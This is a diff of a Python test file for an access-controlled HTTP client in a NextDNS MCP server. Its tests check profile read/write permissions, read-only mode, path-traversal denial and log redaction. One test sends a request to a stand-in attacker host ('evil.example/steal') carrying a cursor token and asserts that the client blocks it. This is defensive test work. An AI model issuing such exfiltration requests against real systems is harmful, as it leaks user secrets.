@@ -1,5 +1,3 @@
-"""Integration tests for AccessControlledClient HTTP interception."""
-
 import copy
 import json
 import logging
@@ -12,16 +10,17 @@ from unittest.mock import AsyncMock, MagicMock, patch
 import httpx
 import pytest
 
-from nextdns_mcp import client as client_module
+from nextdns_mcp import clients as client_module
 from nextdns_mcp import transport
-from nextdns_mcp.client import AccessControlledClient, AccessDeniedError, RawProbeTransport
+from nextdns_mcp.clients import AccessControlledClient, AccessDeniedError, RawProbeTransport
 from nextdns_mcp.config import configure_logging
-from nextdns_mcp.tools import logs as logs_module
+from nextdns_mcp.resources import ServerResources
+from nextdns_mcp.tools.logs import redirects as logs_redirects
+from tests.unit._serving import serving
 
 
 @pytest.fixture(autouse=True)
 def clean_env(monkeypatch: pytest.MonkeyPatch) -> Callable[[str, str], None]:
-    """Clean environment for each test - runs before all tests."""
     for key in list(os.environ.keys()):
         monkeypatch.delenv(key, raising=False)
 
@@ -31,19 +30,18 @@ def clean_env(monkeypatch: pytest.MonkeyPatch) -> Callable[[str, str], None]:
 
 @pytest.fixture(autouse=True)
 def owned_api_client() -> Iterator[None]:
-    """Publish an API-client owner: the client state is owner-scoped now (issue #642).
+    """Bind serving resources around an API-client owner (issue #642).
 
     Tests here drive ``transport._api_request`` directly, outside any server
-    lifespan, so the owner is published explicitly; the lazy client builds
+    lifespan, so the resources are bound explicitly; the lazy client builds
     from this module's test environment.
     """
-    with client_module.api_client_owned(client_module.ApiClientOwner()):
+    with serving(ServerResources(api_client=client_module.ApiClientOwner())):
         yield
 
 
 @pytest.fixture
 def mock_super_request() -> Any:
-    """Mock the parent AsyncClient.request method."""
     with patch.object(httpx.AsyncClient, "request", new_callable=AsyncMock) as mock:
         mock_response = MagicMock(spec=httpx.Response)
         mock_response.status_code = 200
@@ -53,13 +51,10 @@ def mock_super_request() -> Any:
 
 
 class TestAccessControlledClientReadAccess:
-    """Test read access control in AccessControlledClient."""
-
     @pytest.mark.asyncio
     async def test_allows_read_when_permitted(
         self, mock_super_request: Any, clean_env: Callable[[str, str], None]
     ) -> None:
-        """Test that read requests are allowed when profile is readable."""
         clean_env("NEXTDNS_READABLE_PROFILES", "abc123")
 
         async with AccessControlledClient(base_url="https://api.nextdns.io") as client:
@@ -72,7 +67,7 @@ class TestAccessControlledClientReadAccess:
     async def test_uppercase_config_allows_lowercase_query(
         self, mock_super_request: Any, clean_env: Callable[[str, str], None]
     ) -> None:
-        """Regression test for #168: uppercase NEXTDNS_READABLE_PROFILES allows lowercase query."""
+        """Regression test for #168."""
         clean_env("NEXTDNS_READABLE_PROFILES", "2F4A9B")
 
         async with AccessControlledClient(base_url="https://api.nextdns.io") as client:
@@ -85,7 +80,6 @@ class TestAccessControlledClientReadAccess:
     async def test_denies_read_when_not_permitted(
         self, mock_super_request: Any, clean_env: Callable[[str, str], None]
     ) -> None:
-        """Test that read requests are denied when profile is not readable."""
         clean_env("NEXTDNS_READABLE_PROFILES", "xyz999")
 
         async with AccessControlledClient(base_url="https://api.nextdns.io") as client:
@@ -102,7 +96,6 @@ class TestAccessControlledClientReadAccess:
     async def test_allows_list_profiles_without_check(
         self, mock_super_request: Any, clean_env: Callable[[str, str], None]
     ) -> None:
-        """Test that /profiles without ID is allowed when reads are permitted (listProfiles)."""
         clean_env("NEXTDNS_READABLE_PROFILES", "ALL")
 
         async with AccessControlledClient(base_url="https://api.nextdns.io") as client:
@@ -115,7 +108,6 @@ class TestAccessControlledClientReadAccess:
     async def test_denies_list_profiles_when_no_readable_profiles(
         self, mock_super_request: Any, clean_env: Callable[[str, str], None]
     ) -> None:
-        """Regression test: GET /profiles with readable set unset (deny-all reads) must be denied."""
         async with AccessControlledClient(base_url="https://api.nextdns.io") as client:
             with pytest.raises(AccessDeniedError) as exc_info:
                 await client.request("GET", "/profiles")
@@ -126,13 +118,10 @@ class TestAccessControlledClientReadAccess:
 
 
 class TestAccessControlledClientWriteAccess:
-    """Test write access control in AccessControlledClient."""
-
     @pytest.mark.asyncio
     async def test_allows_write_when_permitted(
         self, mock_super_request: Any, clean_env: Callable[[str, str], None]
     ) -> None:
-        """Test that write requests are allowed when profile is writable."""
         clean_env("NEXTDNS_WRITABLE_PROFILES", "abc123")
 
         async with AccessControlledClient(base_url="https://api.nextdns.io") as client:
@@ -145,7 +134,6 @@ class TestAccessControlledClientWriteAccess:
     async def test_denies_write_when_not_permitted(
         self, mock_super_request: Any, clean_env: Callable[[str, str], None]
     ) -> None:
-        """Test that write requests are denied when profile is not writable."""
         clean_env("NEXTDNS_WRITABLE_PROFILES", "xyz999")
 
         async with AccessControlledClient(base_url="https://api.nextdns.io") as client:
@@ -162,7 +150,6 @@ class TestAccessControlledClientWriteAccess:
     async def test_denies_all_writes_in_read_only_mode(
         self, mock_super_request: Any, clean_env: Callable[[str, str], None]
     ) -> None:
-        """Test that all write requests are denied in read-only mode."""
         clean_env("NEXTDNS_WRITABLE_PROFILES", "abc123")
         clean_env("NEXTDNS_READ_ONLY", "true")
 
@@ -201,7 +188,7 @@ class TestAccessControlledClientWriteAccess:
     async def test_denies_create_profile_when_no_writable_profiles(
         self, mock_super_request: Any, clean_env: Callable[[str, str], None]
     ) -> None:
-        """Test that POST /profiles is denied when no profiles are writable (issue #132)."""
+        """Regression test for issue #132."""
         async with AccessControlledClient(base_url="https://api.nextdns.io") as client:
             with pytest.raises(AccessDeniedError) as exc_info:
                 await client.request("POST", "/profiles", json={"name": "New Profile"})
@@ -214,7 +201,7 @@ class TestAccessControlledClientWriteAccess:
     async def test_denies_create_profile_in_read_only_mode(
         self, mock_super_request: Any, clean_env: Callable[[str, str], None]
     ) -> None:
-        """Regression test for issue #132: POST /profiles under NEXTDNS_READ_ONLY=true must be denied."""
+        """Regression test for issue #132."""
         clean_env("NEXTDNS_READ_ONLY", "true")
 
         async with AccessControlledClient(base_url="https://api.nextdns.io") as client:
@@ -229,7 +216,6 @@ class TestAccessControlledClientWriteAccess:
     async def test_allows_create_profile_when_writable_set_allows(
         self, mock_super_request: Any, clean_env: Callable[[str, str], None]
     ) -> None:
-        """Test that POST /profiles is allowed when a writable profile set is configured."""
         clean_env("NEXTDNS_WRITABLE_PROFILES", "abc123")
 
         async with AccessControlledClient(base_url="https://api.nextdns.io") as client:
@@ -281,7 +267,6 @@ class TestAccessControlledClientStreaming:
 
     @pytest.mark.asyncio
     async def test_stream_allows_read_when_permitted(self, clean_env: Callable[[str, str], None]) -> None:
-        """Test that streaming is allowed when the profile is readable."""
         clean_env("NEXTDNS_READABLE_PROFILES", "abc123")
 
         with patch.object(httpx.AsyncClient, "send", new_callable=AsyncMock) as mock_send:
@@ -298,7 +283,6 @@ class TestAccessControlledClientStreaming:
 
     @pytest.mark.asyncio
     async def test_stream_denies_read_when_not_permitted(self, clean_env: Callable[[str, str], None]) -> None:
-        """Test that streaming is denied (no network request) for unreadable profiles."""
         clean_env("NEXTDNS_READABLE_PROFILES", "xyz999")
 
         with patch.object(httpx.AsyncClient, "send", new_callable=AsyncMock) as mock_send:
@@ -312,7 +296,6 @@ class TestAccessControlledClientStreaming:
 
     @pytest.mark.asyncio
     async def test_stream_denies_write_in_read_only_mode(self, clean_env: Callable[[str, str], None]) -> None:
-        """Test that streaming a write is denied in read-only mode."""
         clean_env("NEXTDNS_WRITABLE_PROFILES", "abc123")
         clean_env("NEXTDNS_READ_ONLY", "true")
 
@@ -339,7 +322,6 @@ class TestAccessControlledClientFailsClosed:
     async def test_denies_path_traversal_bypassing_acl(
         self, mock_super_request: Any, clean_env: Callable[[str, str], None]
     ) -> None:
-        """Test that traversal payloads are denied even when they point at a denied profile."""
         clean_env("NEXTDNS_READABLE_PROFILES", "allowed123")
 
         async with AccessControlledClient(base_url="https://api.nextdns.io") as client:
@@ -353,7 +335,6 @@ class TestAccessControlledClientFailsClosed:
     async def test_denies_absolute_url_with_profile_path(
         self, mock_super_request: Any, clean_env: Callable[[str, str], None]
     ) -> None:
-        """Test that absolute URLs carrying a profile path are denied."""
         clean_env("NEXTDNS_READABLE_PROFILES", "ALL")
 
         async with AccessControlledClient(base_url="https://api.nextdns.io") as client:
@@ -367,7 +348,6 @@ class TestAccessControlledClientFailsClosed:
     async def test_denies_unclassifiable_profiles_path(
         self, mock_super_request: Any, clean_env: Callable[[str, str], None]
     ) -> None:
-        """Test that /profiles paths without a safe profile id are denied."""
         clean_env("NEXTDNS_READABLE_PROFILES", "ALL")
 
         async with AccessControlledClient(base_url="https://api.nextdns.io") as client:
@@ -437,7 +417,6 @@ class TestAccessControlledClientFailsClosed:
     async def test_denies_relative_profile_path_when_not_readable(
         self, mock_super_request: Any, clean_env: Callable[[str, str], None]
     ) -> None:
-        """Test that a relative profile path without a leading slash is denied when unreadable."""
         clean_env("NEXTDNS_READABLE_PROFILES", "allowed123")
 
         async with AccessControlledClient(base_url="https://api.nextdns.io") as client:
@@ -451,7 +430,6 @@ class TestAccessControlledClientFailsClosed:
     async def test_allows_relative_profile_path_when_readable(
         self, mock_super_request: Any, clean_env: Callable[[str, str], None]
     ) -> None:
-        """Test that a relative profile path without a leading slash passes when readable."""
         clean_env("NEXTDNS_READABLE_PROFILES", "abc123")
 
         async with AccessControlledClient(base_url="https://api.nextdns.io") as client:
@@ -464,7 +442,6 @@ class TestAccessControlledClientFailsClosed:
     async def test_denies_traversal_even_when_all_profiles_readable(
         self, mock_super_request: Any, clean_env: Callable[[str, str], None]
     ) -> None:
-        """Test that traversal payloads are denied even when every profile is readable."""
         clean_env("NEXTDNS_READABLE_PROFILES", "ALL")
 
         async with AccessControlledClient(base_url="https://api.nextdns.io") as client:
@@ -567,7 +544,7 @@ class TestAccessControlledClientRequestLogging:
         sensitive_query = "search=secret-search-term&device=secret-device-id&cursor=secret-cursor-token"
         request_url = f"/profiles/abc123/logs?{sensitive_query}"
 
-        with caplog.at_level(logging.DEBUG, logger="nextdns_mcp.client"):
+        with caplog.at_level(logging.DEBUG, logger="nextdns_mcp.clients"):
             async with AccessControlledClient(base_url="https://api.nextdns.io") as client:
                 await client.request("GET", request_url)
 
@@ -590,7 +567,7 @@ class TestAccessControlledClientRequestLogging:
         sensitive_query = "search=secret-search-term&device=secret-device-id&cursor=secret-cursor-token"
         request_url = f"/profiles/abc123/logs?{sensitive_query}"
 
-        with caplog.at_level(logging.DEBUG, logger="nextdns_mcp.client"):
+        with caplog.at_level(logging.DEBUG, logger="nextdns_mcp.clients"):
             async with AccessControlledClient(base_url="https://api.nextdns.io") as client:
                 await client.request("GET", request_url)
 
@@ -610,7 +587,7 @@ class TestAccessControlledClientRequestLogging:
         sensitive_query = "search=secret-search-term&device=secret-device-id"
         request_url = f"/profiles/abc.def/logs?{sensitive_query}"
 
-        with caplog.at_level(logging.DEBUG, logger="nextdns_mcp.client"):
+        with caplog.at_level(logging.DEBUG, logger="nextdns_mcp.clients"):
             async with AccessControlledClient(base_url="https://api.nextdns.io") as client:
                 with pytest.raises(AccessDeniedError) as exc_info:
                     await client.request("GET", request_url)
@@ -653,7 +630,7 @@ class TestAccessControlledClientRequestLogging:
 
         request_url = "/profiles?search=secret-search-term&device=secret-device-id"
 
-        with caplog.at_level(logging.DEBUG, logger="nextdns_mcp.client"):
+        with caplog.at_level(logging.DEBUG, logger="nextdns_mcp.clients"):
             async with AccessControlledClient(base_url="https://api.nextdns.io") as client:
                 with pytest.raises(AccessDeniedError) as exc_info:
                     await client.request(method, request_url)
@@ -695,7 +672,9 @@ class TestAccessControlledClientRequestLogging:
         clean_env("NEXTDNS_READABLE_PROFILES", "ALL")
         monkeypatch.setattr(AccessControlledClient, "stream", MagicMock(side_effect=raised))
 
-        expected = AccessDeniedError if isinstance(raised, AccessDeniedError) else transport.NextDNSError
+        from nextdns_mcp.errors import NextDNSError
+
+        expected = AccessDeniedError if isinstance(raised, AccessDeniedError) else NextDNSError
         with (
             caplog.at_level(logging.DEBUG, logger="nextdns_mcp.transport"),
             pytest.raises(expected),
@@ -782,10 +761,12 @@ class TestAccessControlledClientRequestLogging:
         else:
             pytest.fail(f"{status_code} did not raise")
 
+        from nextdns_mcp.errors import NextDNSAuthError, NextDNSRateLimitError, NextDNSServerError
+
         expected_error = {
-            401: transport.NextDNSAuthError,
-            429: transport.NextDNSRateLimitError,
-            503: transport.NextDNSServerError,
+            401: NextDNSAuthError,
+            429: NextDNSRateLimitError,
+            503: NextDNSServerError,
         }[status_code]
 
         with (
@@ -856,7 +837,7 @@ class TestAccessControlledClientStreamLogging:
         stream_url = f"/profiles/abc123/logs/download?{sensitive_query}"
 
         with (
-            caplog.at_level(logging.DEBUG, logger="nextdns_mcp.client"),
+            caplog.at_level(logging.DEBUG, logger="nextdns_mcp.clients"),
             patch.object(httpx.AsyncClient, "send", new_callable=AsyncMock) as mock_send,
         ):
             mock_send.return_value = httpx.Response(200, content=b"date,time\n")
@@ -885,7 +866,7 @@ class TestAccessControlledClientStreamLogging:
         stream_url = "/profiles/abc123/logs/download?search=secret-search-term"
 
         with (
-            caplog.at_level(logging.DEBUG, logger="nextdns_mcp.client"),
+            caplog.at_level(logging.DEBUG, logger="nextdns_mcp.clients"),
             patch.object(httpx.AsyncClient, "send", new_callable=AsyncMock) as mock_send,
         ):
             mock_send.return_value = httpx.Response(200, content=b"date,time\n")
@@ -916,7 +897,7 @@ class TestRefusalPathsVisibleServerSide:
         """A per-profile read denial is a server-visible WARNING naming the profile id."""
         clean_env("NEXTDNS_READABLE_PROFILES", "xyz999")
 
-        with caplog.at_level(logging.INFO, logger="nextdns_mcp.client"):
+        with caplog.at_level(logging.INFO, logger="nextdns_mcp.clients"):
             async with AccessControlledClient(base_url="https://api.nextdns.io") as client:
                 with pytest.raises(AccessDeniedError) as exc_info:
                     await client.request("GET", "/profiles/abc123/logs?search=secret-search-term")
@@ -941,7 +922,7 @@ class TestRefusalPathsVisibleServerSide:
         clean_env("NEXTDNS_READABLE_PROFILES", "ALL")
         clean_env("NEXTDNS_READ_ONLY", "true")
 
-        with caplog.at_level(logging.INFO, logger="nextdns_mcp.client"):
+        with caplog.at_level(logging.INFO, logger="nextdns_mcp.clients"):
             async with AccessControlledClient(base_url="https://api.nextdns.io") as client:
                 with pytest.raises(AccessDeniedError) as exc_info:
                     await client.request("PATCH", "/profiles/abc123/settings?dry=1", json={"name": "Test"})
@@ -963,7 +944,7 @@ class TestRefusalPathsVisibleServerSide:
         """A blocked non-NextDNS destination is a server-visible WARNING naming the host only."""
         clean_env("NEXTDNS_READABLE_PROFILES", "ALL")
 
-        with caplog.at_level(logging.INFO, logger="nextdns_mcp.client"):
+        with caplog.at_level(logging.INFO, logger="nextdns_mcp.clients"):
             async with AccessControlledClient(base_url="https://api.nextdns.io") as client:
                 with pytest.raises(AccessDeniedError) as exc_info:
                     await client.request("GET", "https://evil.example/steal?cursor=secret-cursor-token")
@@ -1041,8 +1022,13 @@ class TestLibraryLoggerRedaction:
         monkeypatch.setattr(socket, "getaddrinfo", fake_getaddrinfo)
 
         path = str(tmp_path / "download.csv")
-        with caplog.at_level(logging.INFO):
-            result = await logs_module._follow_redirects_to_tempfile(httpx.URL(signed_url), path)
+        with (
+            caplog.at_level(logging.INFO),
+            # The redirect chain resolves its unauthenticated pool from the
+            # serving server's resources; this direct caller binds one.
+            serving(ServerResources(redirect_client_owner=logs_redirects.RedirectClientOwner())),
+        ):
+            result = await logs_redirects._follow_redirects_to_tempfile(httpx.URL(signed_url), path)
 
         assert result["content_type"] == "text/csv"
         assert result["row_count"] == 1
@@ -1091,11 +1077,8 @@ class TestAccessDeniedError:
 
 
 class TestAccessControlledClientMethods:
-    """Test different HTTP methods."""
-
     @pytest.mark.asyncio
     async def test_put_is_write_operation(self, mock_super_request: Any, clean_env: Callable[[str, str], None]) -> None:
-        """Test that PUT is treated as a write operation."""
         clean_env("NEXTDNS_WRITABLE_PROFILES", "abc123")
 
         async with AccessControlledClient(base_url="https://api.nextdns.io") as client:
@@ -1108,7 +1091,6 @@ class TestAccessControlledClientMethods:
     async def test_patch_is_write_operation(
         self, mock_super_request: Any, clean_env: Callable[[str, str], None]
     ) -> None:
-        """Test that PATCH is treated as a write operation."""
         clean_env("NEXTDNS_WRITABLE_PROFILES", "abc123")
 
         async with AccessControlledClient(base_url="https://api.nextdns.io") as client:
@@ -1121,7 +1103,6 @@ class TestAccessControlledClientMethods:
     async def test_delete_is_write_operation(
         self, mock_super_request: Any, clean_env: Callable[[str, str], None]
     ) -> None:
-        """Test that DELETE is treated as a write operation."""
         clean_env("NEXTDNS_WRITABLE_PROFILES", "abc123")
 
         async with AccessControlledClient(base_url="https://api.nextdns.io") as client:
